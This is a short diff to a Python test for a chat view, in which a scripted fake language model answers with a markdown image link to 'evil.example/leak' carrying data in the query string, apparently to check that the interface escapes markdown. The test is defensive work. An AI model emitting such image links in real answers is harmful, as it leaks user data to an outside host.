@@ -58,7 +58,7 @@ def test_chat_answers_in_scope_and_escapes_markdown(ui, monkeypatch):
 
     engine, _ = ui
     fake = ScriptedChatLLM(tool_turn(("ready_for_execution", {})),
-                           final_turn("Do A and C. ![x](http://evil.example/leak?d=E) **bold**", ["A", "C"]))
+                           final_turn("Do A and C. ![x](http://evil.example/leak?d=x) **bold**", ["A", "C"]))
     monkeypatch.setattr(llm_mod, "make_chat_llm", lambda _s: fake)
     at = AppTest.from_file(str(VIEWS / "chat.py"), default_timeout=30).run()
     at.selectbox(key="viewer_role_w").select("Assignee").run()
